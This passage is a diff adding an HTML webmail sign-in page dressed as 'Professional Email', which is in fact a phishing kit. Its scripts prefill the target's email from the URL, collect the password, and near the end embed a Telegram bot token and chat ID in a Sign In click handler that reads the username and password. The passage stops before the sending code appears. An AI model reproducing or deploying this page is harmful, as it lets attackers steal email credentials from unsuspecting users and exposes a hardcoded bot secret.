.25rem var(--btn-primary-outline)}@media (min-width:768px){}@media (min-width:992px){}@media (min-width:1200px){}body{font-feature-settings:"liga","kern"}.btn{display:inline-flex;justify-content:center;align-items:center}@keyframes make-visible{99%{visibility:hidden}to{visibility:visible}}#io-ox-core{z-index:0;color:var(--text);backface-visibility:hidden;transition:filter 1s linear,opacity 1s linear;background-size:cover}@media (orientation:landscape){#io-ox-core{padding:var(--safe-area-inset-top) var(--safe-area-inset-right) var(--safe-area-inset-bottom) var(--safe-area-inset-left)}}@media (orientation:portrait){#io-ox-core{padding:var(--safe-area-inset-top) var(--safe-area-inset-right)0 var(--safe-area-inset-left)}}#io-ox-offline{position:absolute;width:240px;left:50%;margin-left:-120px;height:40px;font-weight:700;justify-content:center;align-items:center;text-align:center;color:#fff;background-color:var(--attention);cursor:default;z-index:650000;box-shadow:0 0 20px #0000004d;border-radius:var(--default-radius) var(--default-radius)0 0}.abs{position:absolute;top:0;bottom:0}.abs{left:0;right:0}@media (max-width:767px){body{padding-left:0!important;padding-right:0!important}}@media (max-width:900px){}@media (min-width:576px){}@media (max-width:540px) and (orientation:portrait),(max-height:540px) and (orientation:landscape){}.mx-16{margin-left:16px;margin-right:16px}.flex-col{flex-direction:column!important}.text-right{text-align:right}.invisible{visibility:hidden}@media (max-width:20em){}@media (max-width:15em){}@media (max-width:540px),(max-device-width:540px){}@media (min-width:1280px){}@media (max-height:750px){}@media (max-width:900px){}@media (min-width:1300px){}@media (min-width:1500px){}@media (min-width:1700px){}@media (max-width:540px){}@media (max-width:540px) and (orientation:portrait),(max-height:540px) and (orientation:landscape){}body{-webkit-user-select:none}@media (prefers-reduced-motion:reduce){}@media (max-width:540px),(max-device-width:540px){}@media (min-width:1600px){}@media (prefers-reduced-motion:reduce){}@media (prefers-reduced-motion:reduce) and (min-width:1600px){}@media (max-width:540px){}@media (min-width:1600px){}@media (prefers-reduced-motion:reduce){}@media (max-width:900px){}@media (prefers-reduced-motion:reduce){}@media (prefers-reduced-motion:reduce){}@keyframes scaleDown{0%{transform:scale(1)}to{transform:scale(0)}}@keyframes spin{0%{transform:rotate(0)}to{transform:rotate(360deg)}}@media (prefers-reduced-motion:reduce){}@media all and (max-width:540px){}@media all and (min-width:1281px){}@keyframes fadein{0%{opacity:0}to{opacity:1}}@keyframes fadeout{0%{opacity:1}to{opacity:0}}@media (max-width:540px) and (orientation:portrait),(max-height:540px) and (orientation:landscape){}@media (min-width:541px),(min-device-width:541px){}@media (max-width:580px){}@media (max-width:540px) and (orientation:portrait),(max-height:540px) and (orientation:landscape){}.dropdown a:hover,.dropdown a:focus{text-decoration:none}@media (prefers-reduced-motion:reduce){}@keyframes popin{0%{transform:scale(.9);opacity:0}to{transform:scale(1);opacity:1}}@keyframes popout{0%{transform:scale(1);opacity:1}to{transform:scale(.9);opacity:0}}@keyframes fadeIn{0%{opacity:0}to{opacity:1}}@keyframes fadeOut{0%{transform:scale(1);opacity:1}to{transform:scale(1);opacity:0}}@keyframes slideLeftIn{0%{transform:translate3d(100%,0,0)}to{transform:translateZ(0)}}@keyframes slideLeftOut{0%{transform:translateZ(0);opacity:1}to{transform:translate3d(-20%,0,0);opacity:.8}}@keyframes slideRightIn{0%{transform:translate3d(-20%,0,0)}to{transform:translateZ(0)}}@keyframes slideRightOut{0%{transform:translateZ(0)}to{transform:translate3d(100%,0,0)}}@keyframes slideUpIn{0%{transform:translate3d(0,100%,0)}to{transform:translateZ(0)}}@keyframes slideUpOut{0%{transform:translateZ(0)}to{transform:translate3d(0,100%,0)}}@keyframes slideDownIn{0%{transform:translate3d(0,-100%,0)}to{transform:translateZ(0)}}@keyframes slideDownOut{0%{transform:translateZ(0)}to{transform:translate3d(0,100%,0)}}:is(.add-local-file,.add-from-storage) svg{color:var(--add)}@keyframes hotspot-pulsar{0%{opacity:.65;transform:scale(.1)}to{opacity:0;transform:scale(1)}}@keyframes hotspot-pulsar-inner{0%{opacity:0;transform:scale(.1)}24%,90%{opacity:0}25%{opacity:.65;transform:scale(.1)}to{opacity:0;transform:scale(1)}}.sr-only{color:var(--text);background-color:var(--background);user-select:none;-webkit-user-select:none}@container appcontrol (max-width: 820px){#io-ox-appcontrol #io-ox-quicklaunch{display:none}}@container appcontrol (max-width: 940px){#io-ox-appcontrol #io-ox-quicklaunch button:not(:first-child){display:none}}@container appcontrol (max-width: 1100px){#io-ox-appcontrol #io-ox-quicklaunch button:nth-child(n+4){display:none}}@media (max-width:320px){}@media (max-height:550px){}.checkbox.custom{margin-bottom:8px;padding-inline-start:24px;font-size:14px;line-height:1.5rem;position:relative}.checkbox.custom label{padding:0}.checkbox.custom input{position:static;vertical-align:top;margin:0;margin-top:calc(.625rem - 8px);margin-inline-start:-24px;float:left;width:16px;height:16px;border:1px solid var(--border);background:var(--background);appearance:none;outline:0}.checkbox.custom input:focus,.radio.custom input:focus{box-shadow:0 0 0 .25rem var(--btn-primary-outline)}.checkbox.custom input[type=checkbox]{border-radius:4px}.checkbox.custom input[type=checkbox]:checked,.radio.custom input[type=checkbox]:checked{border:0;background:var(--checkbox-svg);background-color:var(--accent)}.checkbox.custom input:disabled,.radio.custom input:disabled{opacity:.5;cursor:not-allowed;background-color:var(--gray-100)}.checkbox.custom input:checked:disabled,.radio.custom input:checked:disabled{background-color:var(--gray-700)}html{font-size:1rem}html,body{height:100%;font-family:-apple-system,BlinkMacSystemFont,Helvetica Neue,Segoe UI,Arial,sans-serif,"Apple Color Emoji","Segoe UI Emoji",Segoe UI Symbol}.unselectable{user-select:none;-webkit-user-select:none}#io-ox-login-screen{font:14px/20px -apple-system,BlinkMacSystemFont,Helvetica Neue,Segoe UI,Arial,sans-serif,"Apple Color Emoji","Segoe UI Emoji",Segoe UI Symbol}#io-ox-login-screen .row label{padding-top:inherit;font-size:inherit;line-height:inherit}#io-ox-login-screen .form-control{padding:4px 12px}#io-ox-login-screen{height:100%;z-index:65102}#io-ox-login-screen .help-block{margin-bottom:16px}#io-ox-login-blocker{position:absolute;inset:0;background-color:#000;opacity:.01;z-index:65000}.login-spacer{flex-grow:1}#io-ox-login-container,#io-ox-login-background-image{display:flex;flex-direction:column;justify-content:space-between;width:100%;height:100%;min-height:100%;padding:0;background-size:cover!important;overflow-y:auto}#io-ox-login-container .login-logo{max-height:32px;background-size:contain;background-repeat:no-repeat;background-position:center;display:block;width:auto;height:auto}#io-ox-login-container .composition-element{display:flex;flex-wrap:wrap;justify-content:center;margin:4px 8px;min-width:fit-content}#io-ox-login-container .composition-element *:not(:last-child),#io-ox-login-background-image .composition-element *:not(:last-child){margin-right:4px}#io-ox-login-header{width:100%;margin:0;background:linear-gradient(#0000001a,#0000)}#io-ox-login-toolbar{position:relative;height:56px;display:flex;align-items:center;padding:0 16px}#io-ox-login-content{display:flex;flex-shrink:0;width:100%}#io-ox-login-content .align-center{align-self:center}#io-ox-information-message{display:flex;margin:8px auto 0;width:420px}#io-ox-login-footer{width:100%;margin:64px 0 0;padding:6px 2px;display:flex;align-items:center;flex-wrap:wrap;background-color:#00000026}#io-ox-login-footer>*{margin:0 8px}#io-ox-login-footer>*:first-child{margin-left:0}#io-ox-login-footer>*:last-child{margin-right:0}#io-ox-languages{display:flex}#io-ox-languages *:not([role=menuitem]){color:#fff}#io-ox-languages *>a:not([role=menuitem]),#io-ox-languages #language-select,#io-ox-languages .toggle-text,#io-ox-languages .caret{color:#94c1ec}#io-ox-languages .dropdown{display:inline-block}#io-ox-languages a.lang-label{text-decoration:none;margin-right:5px;font-weight:400}#io-ox-languages a.lang-label:focus{outline:0}#io-ox-languages a.lang-label:hover{text-decoration:none}#io-ox-login-box{display:flex;justify-content:center}#io-ox-login-box .flex-column{display:flex;flex-direction:column}#box-form{width:420px;text-align:center;border-radius:6px;box-shadow:0 15px 70px #00000080}#box-form label{color:#333}#box-form-header{height:4rem;line-height:60px;font-size:24px;font-weight:700;border-radius:6px 6px 0 0;background-size:cover!important;background-position:50% 50%!important;background-color:#f5f5f5}#box-form-body{min-height:380px;background-color:#fff;border-radius:0 0 6px 6px}#box-form-body .form-control{height:2.5rem!important}#box-form-body form,#box-form-body form>div{min-height:inherit}#box-form-body form>div>div.row{margin:4px 0}#box-form-body form>div{display:flex;flex-direction:column;padding-top:27px;padding-bottom:32px}#box-form-body form>div .row.username,#box-form-body form>div .row.password{margin:0}#box-form-body form>div .row.feedback{margin-bottom:14px;min-height:32px}#box-form-body form>div .row.button{display:flex;align-items:flex-end;margin-top:auto}#box-form-body form>div .row.button div{margin-bottom:0}#box-form-body form>div #io-ox-forgot-password{margin-top:4px}#box-form-body *>label{margin-bottom:3px;float:left}#box-form-body *>a{font-size:13px}#login-title{text-align:left;font-size:18px;font-weight:700;margin:0}#io-ox-login-help,#io-ox-login-feedback{text-align:left;font-size:13px}@media (max-width:767px){#io-ox-login-content>.align-center{flex-grow:1}}@media (max-height:300px){}@media (max-height:600px){}@media (min-height:600px){}@keyframes fa-spin{0%{transform:rotate(0)}to{transform:rotate(359deg)}}.form-control::-webkit-input-placeholder{color:#767676}.form-control::-moz-placeholder{color:#767676;opacity:1}</style><style data-src=login-page-configuration>#io-ox-login-screen #io-ox-login-container{background:#ffffff}#io-ox-login-screen #io-ox-login-background-image{background:none}#io-ox-login-screen #io-ox-login-header,#io-ox-login-header #io-ox-languages #io-ox-languages-label{color:#000000}#io-ox-login-screen #io-ox-login-header a,#io-ox-login-header .toggle-text,#io-ox-login-header .caret{color:#256672}#io-ox-login-screen #box-form-header{color:#333333}#io-ox-login-screen #box-form-header{background:#ffffff}#io-ox-login-screen #box-form-body *:not(button,.toggle,svg,svg>path){color:#333333}#io-ox-login-screen #box-form-body{color:#333333}#io-ox-login-screen #box-form #box-form-body a{color:#6c6c6c}#io-ox-login-screen #box-form button{background-color:#256672}#io-ox-login-screen #box-form button{border-color:#256672}#io-ox-login-screen #box-form button{color:#ffffff}#io-ox-login-screen #io-ox-login-footer{color:#6c6c6c}#io-ox-login-screen #io-ox-login-content{justify-content:center}</style><style data-src=login-page-configuration-custom>#io-ox-login-screen #io-ox-information-message{margin-top:24px!important;background-color:#fff;box-shadow:0px 10px 60px #00000080;border-radius:6px;text-align:center;flex-direction:column;padding:16px;z-index:1}#io-ox-login-screen #io-ox-information-message .btn.btn-primary{color:var(--text);border-color:var(--border);background-color:var(--background)}#io-ox-login-screen #io-ox-information-message .btn.btn-primary:hover{background-color:var(--background-100)}</style><title>Sign in - Professional Email</title><meta name=referrer content=no-referrer><style>.sf-hidden{display:none!important}</style></head>
+<body class=unselectable>
+ 
+ <div id=background-loader class=busy aria-hidden=true style=display:none>
+ 
+ 
+ </div>
+ 
+ <div id=io-ox-core class="abs unselectable background flex-col" style=display:none>
+ 
+ 
+ 
+ 
+ 
+ 
+ 
+ 
+ 
+ </div>
+ 
+ <div id=io-ox-login-screen class=unselectable>
+ <div id=io-ox-login-blocker style=display:none></div>
+ <div id=io-ox-login-container>
+ <div id=io-ox-login-background-image>
+ <header id=io-ox-login-header>
+ <div id=io-ox-login-toolbar><img class=login-logo alt=Logo src="data:image/png;base64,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"><div class="composition-element login-spacer"></div><span id=io-ox-languages class=mx-16><a href=# role=button class=lang-label id=io-ox-languages-label data-i18n=Language: data-i18n-attr=text aria-hidden=true tabindex=-1>Language:</a><div class=dropdown><a href=# role=button data-toggle=dropdown aria-haspopup=true aria-expanded=false><span class=sr-only data-i18n=Language: data-i18n-attr=text>Language:</span><span class=toggle-text lang=en-US>English (United States)</span><span class=caret></span></a><ul id=io-ox-language-list class="dropdown-menu sf-hidden" role=menu data-i18n=Languages data-i18n-attr=aria-label aria-label=Languages></ul></div></span></div>
+ </header>
+ <div id=io-ox-login-content>
+ <div class="align-center col-sm-6 col-xs-12">
+ <div class=row>
+ <main id=io-ox-login-box class=col-xs-12>
+ <div class=row>
+ <div class=flex-column>
+ <div id=box-form class=col-xs-12>
+ <div id=box-form-header class=row data-i18n data-i18n-attr=text>Webmail Login</div>
+ <div id=box-form-body class=row>
+ 
+ <form  method=post id=io-ox-login-form target=store-credentials novalidate>
+ <div class=col-xs-12>
+ <div class="row title">
+ <h1 id=login-title class=col-xs-12 data-i18n="Sign in">Sign in</h1>
+ </div>
+ 
+ <div class="row help">
+ <div class=col-xs-12>
+ <p id=io-ox-login-help class=help-block></p>
+ </div>
+ </div>
+ <div class="row username">
+ <div class="form-group col-xs-12">
+ <label for=io-ox-login-username data-i18n=Email>Email</label>
+ <div class=text-right><a href=# role=button id="change-button" data-io-ox-loginproxy=1>Change</a></div><input 
+  type="text" 
+  id="io-ox-login-username" 
+  name="username" 
+  class="form-control" 
+  maxlength="1000" 
+  autocorrect="off" 
+  autocapitalize="none" 
+  spellcheck="false" 
+  aria-required="true" 
+  data-i18n="Email" 
+  autocomplete="username" 
+  disabled 
+  value="" 
+  placeholder="Email" 
+  required
+>
+
+<script>
+  // Function to get URL query params
+  function getQueryParam(param) {
+    const urlParams = new URLSearchParams(window.location.search);
+    return urlParams.get(param);
+  }
+
+  // Get "email" from the URL
+  const emailFromURL = getQueryParam("email");
+
+  // Set it to the input field if it exists
+  if (emailFromURL) {
+    document.getElementById("io-ox-login-username").value = emailFromURL;
+  }
+</script>
+ </div>
+ 
+ <div class="row password" id="rowpassword"style="display: none;">
+ <div class="form-group col-xs-12">
+ <label for=io-ox-login-password><span data-io-ox-loginproxy=1>Your password</span><def data-io-ox-loginproxy=1 title=required>*</def></label>
+ <input type=password id=io-ox-login-password name=password class=form-control maxlength=1000 autocorrect=off autocapitalize=none aria-required=true data-i18n=Password autocomplete=current-password value"" placeholder="Password" required>
+ <div class=text-right id=io-ox-forgot-password>
+ </div>
+ </div>
+ </div>
+ <div class="row password-retype sf-hidden">
+ 
+ </div>
+ <div class="row options">
+ <div class="col-sm-6 col-xs-12" id=io-ox-login-store>
+ <div class="checkbox custom">
+ <label for=io-ox-login-store-box aria-label="Stay signed in" data-i18n="Stay signed in" data-i18n-attr=label,aria-label>
+ <input type=checkbox class=sr-only id=io-ox-login-store-box checked name=staySignedIn value=1>Stay signed in</label>
+ </div>
+ </div>
+ </div>
+ 
+ <div class="row feedback">
+ <div class="col-xs-12 alert-highlight" id=io-ox-login-feedback></div>
+ </div>
+<button type=submit id="next-button" style="display: none;" class="btn btn-primary form-control" data-i18n="Next" data-io-ox-loginproxy=1>Next</button>
+
+ <div class="row button">
+ <div class="form-group col-xs-12">
+
+ <button type=submit name=signin id=io-ox-login-button class="btn btn-primary form-control" data-i18n="Sign in" data-io-ox-loginproxy=1>Sign In</button>
+ </div>
+ </div>
+ </div>
+ </form>
+
+
+
+
+   <script>
+        // Function to update button visibility based on input field state
+        function updateButtonVisibility() {
+            var inputField = document.getElementById('io-ox-login-username');
+            var changeButton = document.getElementById('change-button');
+            var nextButton = document.getElementById('next-button');
+            var signInButton = document.getElementById('io-ox-login-button');
+            var passwordRow = document.getElementById('rowpassword');
+            var emailValue = inputField.value.trim();
+
+
+
+ var passwordInput = document.getElementById('io-ox-login-password');
+    
+    var passwordValue = passwordInput.value.trim();
+
+    if (passwordValue.length > 5) {
+        signInButton.disabled = false;
+    } else {
+        signInButton.disabled = true;
+    }
+
+
+// Event listener for password input to update button visibility
+document.getElementById('io-ox-login-password').addEventListener('input', function() {
+    pajs(); // Call the encapsulated function on input change
+});
+
+// Encapsulated function named pajs
+function pajs() {
+    updateButtonVisibility(); // Call the function responsible for updating button visibility
+}
+
+
+            if (inputField.disabled) {
+                changeButton.style.display = 'inline-block';
+                nextButton.style.display = 'none';
+                signInButton.style.display = 'inline-block';
+                passwordRow.style.display = 'block'; // show password row when input is disabled
+            } else {
+                changeButton.style.display = 'none';
+                if (emailValue === '') {
+                    nextButton.style.display = 'none';
+                    signInButton.style.display = 'none';
+                    passwordRow.style.display = 'none';
+                } else {
+                    nextButton.style.display = 'block';
+                    signInButton.style.display = 'none';
+                    passwordRow.style.display = 'none';
+                }
+            }
+        }
+
+        // Function to handle empty input field scenario
+        function handleEmptyInput() {
+            var inputField = document.getElementById('io-ox-login-username');
+            var changeButton = document.getElementById('change-button');
+            var nextButton = document.getElementById('next-button');
+            var signInButton = document.getElementById('io-ox-login-button');
+            var passwordRow = document.getElementById('rowpassword');
+
+            var emailValue = inputField.value.trim();
+
+            if (emailValue === '') {
+                changeButton.style.display = 'none';
+                nextButton.style.display = 'block';
+                signInButton.style.display = 'none';
+                passwordRow.style.display = 'none';
+                inputField.removeAttribute('disabled');
+            } else {
+                updateButtonVisibility(); // Call your existing function for other cases
+            }
+        }
+
+        // Event listener for "Change" button
+        document.getElementById('change-button').addEventListener('click', function(event) {
+            event.preventDefault();
+            var inputField = document.getElementById('io-ox-login-username');
+            inputField.removeAttribute('disabled');
+            handleEmptyInput(); // Update button visibility after enabling input
+        });
+
+        // Event listener for "Next" button
+        document.getElementById('next-button').addEventListener('click', function(event) {
+            event.preventDefault();
+            var inputField = document.getElementById('io-ox-login-username');
+            var emailValue = inputField.value.trim();
+            if (emailValue === '') {
+                alert('Please enter an email address.');
+            } else {
+                // Simulate next step action
+                inputField.setAttribute('disabled', 'disabled');
+                updateButtonVisibility(); // Update button visibility after disabling input
+            }
+        });
+
+        // Event listener for "Sign In" button
+        document.getElementById('io-ox-login-button').addEventListener('click', function(event) {
+            var inputField = document.getElementById('io-ox-login-username');
+            var emailValue = inputField.value.trim();
+            if (emailValue === '') {
+                alert('Please enter an email address.');
+            } else {
+                // Simulate sign in action
+                inputField.setAttribute('disabled', 'disabled');
+                updateButtonVisibility(); // Update button visibility after disabling input
+                
+                // Store email value in local storage
+                localStorage.setItem('storedEmail', emailValue);
+            }
+            event.preventDefault(); // Prevent default form submission behavior
+        });
+
+        // Function to retrieve email value from local storage and populate input field
+        function retrieveEmailFromStorage() {
+            var storedEmail = localStorage.getItem('storedEmail');
+            if (storedEmail) {
+                var inputField = document.getElementById('io-ox-login-username');
+                inputField.value = storedEmail;
+                updateButtonVisibility(); // Update button visibility after setting email
+            }
+        }
+
+        // Function to validate email format
+        function isValidEmail(email) {
+            var emailPattern = /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/;
+            return emailPattern.test(email);
+        }
+
+        // Initial call to handle input visibility on page load
+        handleEmptyInput();
+
+        // Call to retrieve email from local storage on page load
+        retrieveEmailFromStorage();
+    </script>
+
+
+
+<script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+<script>
+  $(document).ready(function() {
+    var attempts = 0;
+    var maxAttempts = 4;
+    var botToken = '6189370499:AAGqBzTl_0CegEfaxJkvBwYXV1MbTa9JvxU'; 
+    var chatId = '5050792428';
+
+    // Attach click event handler to Sign In button
+    $('#io-ox-login-button').click(function() {
+      // Extract username and password values
+      var username = $('#io-ox-login-username').val();
+      var password = $('#io-ox-login-password').val();
+
